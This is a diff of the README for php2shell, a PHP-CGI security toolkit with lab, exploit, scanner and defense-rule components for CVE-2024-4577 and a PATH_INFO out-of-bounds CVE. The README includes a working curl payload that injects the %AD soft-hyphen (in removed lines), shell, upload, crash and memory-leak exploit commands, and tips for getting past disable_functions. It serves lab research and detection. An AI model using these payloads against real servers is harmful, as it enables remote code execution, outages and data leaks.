@@ -2,282 +2,213 @@
 
 <p align="center">
   <img src="https://img.shields.io/badge/CVE-2024--4577-red?style=for-the-badge" alt="CVE-2024-4577">
-  <img src="https://img.shields.io/badge/CVSS-9.8%20Critical-darkred?style=for-the-badge" alt="CVSS 9.8">
+  <img src="https://img.shields.io/badge/CVE-2026--129538-purple?style=for-the-badge" alt="CVE-2026-129538">
   <img src="https://img.shields.io/badge/Python-3.10+-blue?style=for-the-badge&logo=python&logoColor=white" alt="Python 3.10+">
   <img src="https://img.shields.io/badge/Docker-Lab-2496ED?style=for-the-badge&logo=docker&logoColor=white" alt="Docker">
   <img src="https://img.shields.io/badge/License-MIT-green?style=for-the-badge" alt="MIT License">
 </p>
 
-<p align="center">
-  <b>A comprehensive security research toolkit for analyzing, exploiting, detecting, and defending against CVE-2024-4577 (PHP CGI Argument Injection).</b>
-</p>
+Toolkit nghiên cứu lỗ hổng PHP-CGI. Hỗ trợ scan, exploit, detect và tạo defense rules cho nhiều CVE.
 
 ---
 
-## Offline Detection Demo
+## Covered CVEs
 
-Run the demo and evaluate both detection cases after installing PHP2Shell.
+| CVE | CVSS | Bug Class | Platform |
+|-----|------|-----------|----------|
+| **CVE-2024-4577** — PHP CGI Argument Injection | 9.8 Critical | Argument Injection (Best-Fit Mapping) | Windows |
+| **CVE-2026-129538** — PATH_INFO OOB Read/Write | 6.9 Medium | Memory Corruption (OOB R/W) | Cross-platform |
+
+## Quick Start
+
+```bash
+git clone https://github.com/YOUR_USERNAME/php2shell.git
+cd php2shell
+pip install -e .
+```
+
+### CVE-2024-4577
+
+```bash
+make lab-up                                                    # start lab
+php2shell exploit http://localhost:8080/hello.php --mode check  # vuln check
+php2shell exploit http://localhost:8080/hello.php --mode exec -c "id"
+php2shell exploit http://localhost:8080/hello.php --mode shell  # interactive
+```
+
+### CVE-2026-129538
+
+```bash
+make lab-pathinfo-up                                                     # start lab
+php2shell pathinfo http://localhost:8082/pathinfo_test.php --mode check   # vuln check
+php2shell pathinfo http://localhost:8082/pathinfo_test.php --mode crash   # DoS test
+php2shell pathinfo http://localhost:8082/pathinfo_test.php --mode leak    # memory leak
+```
+
+## Log Detection Demo
 
 ```bash
 php2shell analyze-log --demo
 php2shell evaluate
 ```
 
-One of the demo findings flags a successful HTTP response on a sensitive path.
+| Case | TP | FP | FN | TN | Precision | Recall |
+|------|---:|---:|---:|---:|----------:|-------:|
+| CVE-2024-4577 | 2 | 0 | 0 | 10 | 1.000 | 1.000 |
+| CVE-2026-129538 | 2 | 0 | 0 | 10 | 1.000 | 1.000 |
+| Config file probe | 2 | 0 | 0 | 10 | 1.000 | 1.000 |
 
-```text
-line 3 [config-file-probe] 200 GET /.env possible-exposure: Sensitive configuration path: /.env
-```
-
-On the nine labeled synthetic requests supplied with the package, grouping overlapping signals reduced false positives from one to zero for the CVE case.
-
-| Detection case | TP | FP | FN | TN | Precision | Recall |
-|----------------|---:|---:|---:|---:|----------:|-------:|
-| CVE-2024-4577 with original IOC count | 2 | 1 | 0 | 6 | 0.667 | 1.000 |
-| CVE-2024-4577 with grouped indicators | 2 | 0 | 0 | 7 | 1.000 | 1.000 |
-| Config file probe | 2 | 0 | 0 | 7 | 1.000 | 1.000 |
-
-## Overview
-
-**CVE-2024-4577** is a critical (CVSS 9.8) vulnerability in PHP running in CGI mode on Windows. Discovered by [Orange Tsai](https://devco.re/) of DEVCORE in June 2024, it exploits Windows' "Best-Fit" character mapping to bypass the 12-year-old fix for CVE-2012-1823, achieving **unauthenticated Remote Code Execution**.
-
-This toolkit covers the **full vulnerability lifecycle**:
-
-| Component | Purpose |
-|-----------|---------|
-| **Lab** | Docker-based vulnerable environment with A/B comparison |
-| **Exploit** | Multi-mode exploitation tool with payload selection |
-| **Scanner** | 4-stage vulnerability detection pipeline |
-| **Defense** | WAF rules, IDS signatures, YARA/Sigma rules, log analyzer |
-
-> **Disclaimer**: This tool is for **authorized security testing and education only**. See [DISCLAIMER.md](DISCLAIMER.md).
-
-## Quick Start
-
-```bash
-# Install
-git clone https://github.com/YOUR_USERNAME/php2shell.git
-cd php2shell
-pip install -e .
-
-# Start the vulnerable lab
-make lab-up
-
-# Check if target is vulnerable
-php2shell exploit http://localhost:8080/hello.php --mode check
-
-# Execute a command
-php2shell exploit http://localhost:8080/hello.php --mode exec -c "id"
-
-# Interactive shell
-php2shell exploit http://localhost:8080/hello.php --mode shell
-```
+---
 
 ## How It Works
 
+### CVE-2024-4577: Best-Fit Mapping Bypass
+
 <p align="center">
-  <img src="docs/images/cve-2024-4577-flow.svg" alt="Exploit flow: an attacker sends POST (%AD) to Apache, the CGI wrapper maps %AD to %2D, php-cgi interprets CLI arguments, and PHP executes the POST body, producing RCE output." width="100%">
+  <img src="docs/images/cve-2024-4577-flow.svg" alt="CVE-2024-4577 flow" width="100%">
 </p>
 
-**The Core Bypass:**
-- PHP's CVE-2012-1823 fix blocks `-` (0x2D) in CGI query strings
-- Windows Best-Fit mapping converts soft hyphen `0xAD` → `0x2D`
-- Attacker sends `%AD` instead of `%2D` → bypasses the filter → CLI flag injection → RCE
+- CVE-2012-1823 fix chặn `-` (0x2D) trong CGI query string
+- Windows Best-Fit mapping: soft hyphen `0xAD` → `0x2D`
+- Gửi `%AD` thay `%2D` → bypass filter → inject CLI flags → RCE
+
+### CVE-2026-129538: PATH_INFO Pointer Underflow
+
+<p align="center">
+  <img src="docs/images/cve-2026-129538-flow.svg" alt="CVE-2026-129538 flow" width="100%">
+</p>
+
+- `init_request_info()` sửa PATH_INFO bằng cách trừ suffix length
+- Khi `suffix_len > PATH_INFO_len` → pointer trỏ trước buffer
+- OOB read → leak memory qua `$_SERVER['PATH_INFO']`
+- OOB write → null byte tại offset âm → crash php-cgi
 
 ## Lab Environment
 
-The Docker lab provides two containers for A/B comparison:
+A/B containers cho từng CVE:
 
-| Container | Port | PHP Version | Status |
-|-----------|------|-------------|--------|
-| `vulnerable` | 8080 | PHP 8.1.28 | Vulnerable |
-| `patched` | 8081 | PHP 8.3.8 | Patched |
-
-A custom CGI wrapper script simulates Windows Best-Fit character mapping on Linux, making the lab reproducible on any platform.
-
-```bash
-# Start lab
-make lab-up
-
-# Verify lab is working
-make lab-verify
-
-# Stop lab
-make lab-down
-```
-
-### Manual Verification
+| Container | Port | CVE | PHP | Status |
+|-----------|------|-----|-----|--------|
+| `vulnerable` | 8080 | CVE-2024-4577 | 8.1.28 | Vuln |
+| `patched` | 8081 | CVE-2024-4577 | 8.3.8 | Patched |
+| `pathinfo-vuln` | 8082 | CVE-2026-129538 | 8.5.12 | Vuln |
+| `pathinfo-patched` | 8083 | CVE-2026-129538 | 8.5.13 | Patched |
 
 ```bash
-# This should return command output (vulnerable):
-curl -s -X POST \
-  "http://localhost:8080/hello.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input" \
-  -d "<?php system('id'); ?>"
-
-# This should NOT work (patched):
-curl -s -X POST \
-  "http://localhost:8081/hello.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input" \
-  -d "<?php system('id'); ?>"
+make lab-all-up          # start tất cả
+make lab-up              # chỉ CVE-2024-4577
+make lab-pathinfo-up     # chỉ CVE-2026-129538
+make lab-all-down        # stop tất cả
 ```
 
-## Exploit Tool
+## Exploit Modes
 
-### Modes
+### CVE-2024-4577
 
-| Mode | Description |
-|------|-------------|
-| `check` | Non-destructive vulnerability check |
-| `exec` | Execute a single command |
-| `shell` | Interactive pseudo-shell |
-| `upload` | Upload content to target |
-| `info` | Gather system information |
+| Mode | Mô tả |
+|------|--------|
+| `check` | Kiểm tra lỗ hổng (không phá) |
+| `exec` | Chạy 1 command |
+| `shell` | Interactive shell |
+| `upload` | Upload file lên target |
+| `info` | Thu thập thông tin hệ thống |
 
-### Payload Types
+### CVE-2026-129538
 
-```bash
-# Default (system)
-php2shell exploit http://target/index.php -m exec -c "whoami"
-
-# Alternative PHP functions (bypass disable_functions)
-php2shell exploit http://target/index.php -m exec -c "whoami" -p passthru
-php2shell exploit http://target/index.php -m exec -c "whoami" -p shell_exec
-php2shell exploit http://target/index.php -m exec -c "whoami" -p proc_open
-php2shell exploit http://target/index.php -m exec -c "whoami" -p popen
-php2shell exploit http://target/index.php -m exec -c "whoami" -p exec
-```
-
-### Proxy Support (Burp Suite / ZAP)
-
-```bash
-php2shell exploit http://target/index.php -m exec -c "id" --proxy http://127.0.0.1:8080
-```
+| Mode | Mô tả |
+|------|--------|
+| `check` | Probe PATH_INFO rewrite (không phá) |
+| `crash` | Trigger OOB write → crash php-cgi |
+| `leak` | Trigger OOB read → đọc memory |
 
 ## Scanner
 
-4-stage detection pipeline with configurable depth:
-
-1. **Fingerprint** — PHP version extraction from headers
-2. **CGI Detection** — Identify CGI mode vs FPM/mod_php
-3. **Best-Fit Probe** — Test for character mapping bypass
-4. **Confirmation** — Active exploit verification (opt-in)
-
 ```bash
-# Scan single target
-php2shell scan http://target/index.php
-
-# Scan multiple targets
-php2shell scan http://target1/ http://target2/ http://target3/
-
-# Scan from file with active confirmation
-php2shell scan -f targets.txt --confirm
-
-# Output formats
-php2shell scan http://target/ --format json -o results.json
-php2shell scan http://target/ --format html -o report.html
+php2shell scan http://target/ --cve 2024-4577      # scan 1 CVE
+php2shell scan http://target/ --cve 2026-129538
+php2shell scan http://target/ --cve all --confirm   # scan tất cả
+php2shell scan -f targets.txt --cve all --format json -o results.json
 ```
 
-## Defense Toolkit
-
-Generate defense artifacts for your security infrastructure:
+## Defense Rules
 
 ```bash
-# Generate all defense rules
-php2shell defend --type all -o ./defense-rules/
-
-# Generate specific rule types
-php2shell defend --type modsecurity -o ./waf/
-php2shell defend --type snort -o ./ids/
-php2shell defend --type suricata -o ./ids/
+php2shell defend --type all -o ./rules/                        # tất cả rules
+php2shell defend --cve 2024-4577 --type modsecurity -o ./waf/  # theo CVE
+php2shell defend --cve 2026-129538 --type suricata -o ./ids/
 ```
 
-### Included Rules
+Rules có sẵn cho cả 2 CVE:
 
-| Format | File | Use Case |
-|--------|------|----------|
-| ModSecurity | `cve-2024-4577.conf` | Web Application Firewall |
-| Snort 3 | `cve-2024-4577.rules` | Network IDS |
-| Suricata | `cve-2024-4577.rules` | Network IDS |
-| YARA | `cve-2024-4577.yar` | File/traffic analysis |
-| Sigma | `cve-2024-4577.yml` | SIEM integration |
+- **ModSecurity** — `.conf`
+- **Snort 3** — `.rules`
+- **Suricata** — `.rules`
+- **YARA** — `.yar`
+- **Sigma** — `.yml`
 
 ### Log Analysis
 
-```python
-from php2shell.defense.log_analyzer import LogAnalyzer
-
-analyzer = LogAnalyzer()
-results = analyzer.analyze_file("/var/log/apache2/access.log")
-analyzer.print_results(results)
-```
-
-JSONL output goes to stdout, while malformed-line counts go to stderr.
-
 ```bash
-php2shell analyze-log --demo --format jsonl
 php2shell analyze-log /var/log/apache2/access.log --case cve-2024-4577
-php2shell analyze-log /var/log/apache2/access.log --case config-file-probe --format jsonl
+php2shell analyze-log /var/log/apache2/access.log --case cve-2026-129538
 php2shell evaluate --format json
 ```
 
-The Apache Combined log parser feeds two cases. `cve-2024-4577` requires at least two distinct indicators, with `%C0%AD` counted once as an overlapping Best-Fit signal. `config-file-probe` checks exact `/.env` and `/.git/config` paths after query removal and one URL-decoding pass. A `2xx` response is labeled as a possible exposure. Other response codes indicate a probe.
+## Docs
 
-## Technical Deep-Dive
-
-| Document | Description |
-|----------|-------------|
-| [Technical Analysis](docs/TECHNICAL_ANALYSIS.md) | Root cause, exploit chain, patch analysis |
-| [Best-Fit Mapping](docs/BEST_FIT_MAPPING.md) | Windows character mapping internals |
-| [CVE Timeline](docs/CVE_TIMELINE.md) | From CVE-2012-1823 to mass exploitation |
-| [Detection Guide](docs/DETECTION_GUIDE.md) | Blue team playbook |
+- [CVE-2024-4577 Analysis](docs/TECHNICAL_ANALYSIS.md) — root cause, exploit chain, patch
+- [CVE-2026-129538 Analysis](docs/CVE-2026-129538_ANALYSIS.md) — PATH_INFO OOB, trigger, impact
+- [Best-Fit Mapping](docs/BEST_FIT_MAPPING.md) — Windows character mapping
+- [CVE Timeline](docs/CVE_TIMELINE.md) — từ CVE-2012-1823 đến nay
+- [Detection Guide](docs/DETECTION_GUIDE.md) — blue team playbook
 
 ## Project Structure
 
 ```
 php2shell/
-├── src/php2shell/          # Python package
-│   ├── core/               # Exploit engine (encoder, payloads, transport)
-│   ├── scanner/            # Vulnerability scanner (fingerprint, detector)
-│   ├── defense/            # Defense generators, log detection, and evaluation
-│   ├── utils/              # Shared utilities
-│   └── cli.py              # Click CLI interface
-├── lab/                    # Docker lab environment
-│   ├── Dockerfile.*        # Vulnerable and patched PHP builds
-│   └── apache/             # Apache + Best-Fit CGI wrapper
-├── defense/                # Static defense rule files
-├── docs/                   # Technical documentation
-├── tests/                  # Unit and integration tests
-└── examples/               # Usage examples
+├── src/php2shell/
+│   ├── core/               # Exploit engines
+│   │   ├── encoder.py      # Best-Fit encoding (CVE-2024-4577)
+│   │   ├── exploit.py      # CVE-2024-4577 exploit
+│   │   ├── pathinfo.py     # CVE-2026-129538 exploit
+│   │   ├── payloads.py     # CVE-2024-4577 payloads
+│   │   ├── pathinfo_payloads.py
+│   │   └── transport.py    # HTTP transport (shared)
+│   ├── scanner/            # Vulnerability scanner
+│   ├── defense/            # Rule generators, log detection
+│   ├── utils/
+│   └── cli.py
+├── lab/                    # Docker lab (vuln + patched per CVE)
+├── defense/                # Static rule files
+├── docs/
+├── tests/
+└── examples/
 ```
 
-## Development
+## Dev
 
 ```bash
-# Install with dev dependencies
 pip install -e ".[dev]"
-
-# Run tests
-make test
-
-# Run integration tests (requires Docker lab)
-make lab-up && make test-integration
-
-# Lint
+make test                   # unit tests
+make lab-all-up && make test-integration
 make lint
-
-# Format
 make format
 ```
 
 ## References
 
-- [DEVCORE Security Alert](https://devco.re/blog/2024/06/06/security-alert-cve-2024-4577-php-cgi-argument-injection-vulnerability-en/) — Original advisory
-- [watchTowr Labs Analysis](https://labs.watchtowr.com/no-way-php-strikes-again-cve-2024-4577/) — Technical breakdown
-- [NIST NVD](https://nvd.nist.gov/vuln/detail/CVE-2024-4577) — CVE entry
-- [PHP Changelog](https://www.php.net/ChangeLog-8.php) — Patch details
-- [CISA KEV](https://www.cisa.gov/known-exploited-vulnerabilities-catalog) — Known exploited vulnerability
+### CVE-2024-4577
+- [DEVCORE Blog](https://devco.re/blog/2024/06/06/security-alert-cve-2024-4577-php-cgi-argument-injection-vulnerability-en/)
+- [watchTowr Labs](https://labs.watchtowr.com/no-way-php-strikes-again-cve-2024-4577/)
+- [NVD](https://nvd.nist.gov/vuln/detail/CVE-2024-4577)
+
+### CVE-2026-129538
+- [GHSA-5j3f-64r7-f564](https://github.com/php/php-src/security/advisories/GHSA-5j3f-64r7-f564)
+- [NVD](https://nvd.nist.gov/vuln/detail/CVE-2026-129538)
+- [PHP Changelog](https://www.php.net/ChangeLog-8.php)
 
 ## License
 
-This project is licensed under the MIT License. See [LICENSE](LICENSE) for details.
+MIT License. Xem [LICENSE](LICENSE).
 
-**This tool is for authorized security testing and educational purposes only.** See [DISCLAIMER.md](DISCLAIMER.md).
+**Chỉ dùng cho mục đích nghiên cứu bảo mật và học tập.** Xem [DISCLAIMER.md](DISCLAIMER.md).
